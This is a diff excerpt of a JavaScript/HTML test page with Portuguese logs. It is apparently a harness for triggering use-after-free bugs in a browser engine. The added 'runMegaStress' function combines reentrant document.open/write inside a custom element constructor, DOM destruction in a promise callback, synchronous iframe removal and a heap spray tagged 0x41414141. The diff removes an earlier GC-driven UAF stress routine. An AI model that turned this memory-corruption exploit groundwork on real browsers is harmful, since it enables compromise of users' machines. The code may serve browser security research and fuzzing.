       } catch (e) {
-        log(`CRASH/UNCAUGHT [${t.name}]: ${e}`, 'log-fail');
+        log(`UNCAUGHT/CRASH [${t.name}]: ${e}`, 'log-fail');
       } finally {
         btn.disabled = false;
       }
@@ -626,74 +630,92 @@
   });
 
   window.runAll = async function() {
-    log('=== EXECUTANDO TODA A BATERIA ===', 'log-info');
+    log('=== EXECUTANDO BATERIA V2 (SÍNCRONA) ===', 'log-info');
     for (const t of TESTS) {
       log(`--- Iniciando: ${t.name} ---`, 'log-info');
       try {
         await t.fn.call(t);
       } catch (e) {
-        log(`CRASH/UNCAUGHT [${t.name}]: ${e}`, 'log-fail');
+        log(`UNCAUGHT/CRASH [${t.name}]: ${e}`, 'log-fail');
       }
     }
-    log('=== BATERIA CONCLUÍDA ===', 'log-info');
+    log('=== BATERIA V2 CONCLUÍDA ===', 'log-info');
   };
 
-  window.runProbe = function() {
-    const ua = navigator.userAgent;
-    log('=== PROBE DE AMBIENTE ===', 'log-info');
-    log('User-Agent: ' + ua, 'log-info');
-    log('Promises: ' + (typeof Promise !== 'undefined'), 'log-info');
-    log('MutationObserver: ' + (typeof MutationObserver !== 'undefined'), 'log-info');
-    log('CustomElements: ' + (typeof customElements !== 'undefined'), 'log-info');
-    log('Blob/URL: ' + (typeof Blob !== 'undefined' && typeof URL !== 'undefined'), 'log-info');
-    log('document.write/open/close: ' + (typeof document.write === 'function'), 'log-info');
-  };
+  // Mega stress: combina close + CE + open/write + remove frame + TypedArray spray em loop
+  window.runMegaStress = function() {
+    log('=== MEGA STRESS SÍNCRONO UAF (CLOSE + CE + OPEN + SPRAY) ===', 'log-fail');
+    let round = 0;
 
-  // Stress agressivo combinando todos os vetores + GC contínuo
-  window.runGcUafStress = function() {
-    log('=== INICIANDO STRESS UAF + GC MASSIVO ===', 'log-fail');
-    let cycles = 0;
-    const timer = setInterval(function() {
-      cycles++;
-      for (let i = 0; i < 5; i++) {
-        const { iframe, doc } = createSandboxIframe();
+    function runRound() {
+      round++;
+      for (let i = 0; i < 3; i++) {
+        const { iframe, doc, win } = createSandboxIframe();
         try {
+          win.__killParentFrame = function() {
+            try {
+              iframe.src = 'about:blank';
+              if (iframe.parentNode) iframe.parentNode.removeChild(iframe);
+            } catch (e) {}
+            syncHeapSpray(80, 0x41414141 + round);
+          };
+
           doc.write(`
-            <div id="a"><span id="b"></span></div>
             <script>
-              window.__mt = false;
+              try {
+                if (typeof customElements !== 'undefined' && !window.__def) {
+                  window.__def = true;
+                  class XStress extends HTMLElement {
+                    constructor() {
+                      super();
+                      if (!window.__inCtor) {
+                        window.__inCtor = true;
+                        try { document.open(); document.write('<b>x</b>'); } catch (e) {}
+                      }
+                    }
+                  }
+                  customElements.define('x-stress', XStress);
+                }
+              } catch (e) {}
+
               Promise.resolve().then(function() {
-                window.__mt = true;
-                var a = document.getElementById('a');
-                if (a) a.innerHTML = '';
-                document.open();
-                document.write('<script>1<\/script>');
-                document.close();
+                try {
+                  // 1) destrói DOM/parser
+                  document.documentElement.innerHTML = '';
+                  // 2) open + write reentrante dentro de close()
+                  document.open();
+                  document.write('<script>window.__r=1;<\/script>');
+                  // 3) destrói frame sincronamente + spray
+                  if (typeof window.__killParentFrame === 'function') window.__killParentFrame();
+                  // 4) tenta navegar
+                  try { location.href = 'about:blank'; } catch (e) {}
+                } catch (e) {}
               });
-              document.write('<script>window.__w=1;<\/script>');
+
+              document.write('<x-stress id="s">payload</x-stress>');
             <\/script>
           `);
+
           doc.close();
-          forceGcPressure();
         } catch (e) {
-          log(`CATCH no ciclo ${cycles}: ${e}`, 'log-warn');
+          log(`CATCH round ${round}: ${e}`, 'log-warn');
         } finally {
           destroyIframe(iframe);
         }
       }
-      if (cycles % 10 === 0) {
-        log(`Stress ativo: ${cycles} ciclos concluídos...`, 'log-warn');
+
+      if (round % 5 === 0) log(`Mega stress: round ${round}/30 concluído...`, 'log-warn');
+      if (round < 30) {
+        setTimeout(runRound, 20);
+      } else {
+        log('=== MEGA STRESS FINALIZADO (sem crash do processo) ===', 'log-pass');
       }
-      if (cycles >= 50) {
-        clearInterval(timer);
-        log('=== STRESS FINALIZADO SEM CRASH DO PROCESSO ===', 'log-pass');
-      }
-    }, 50);
+    }
+
+    runRound();
   };
 
-  // Inicialização
-  log('Ambiente pronto. Clique em um teste ou em "Executar Todos".', 'log-info');
-  runProbe();
+  log('Bateria v2 pronta. Clique em um teste ou no MEGA STRESS.', 'log-info');
 })();
 </script>
 </body>
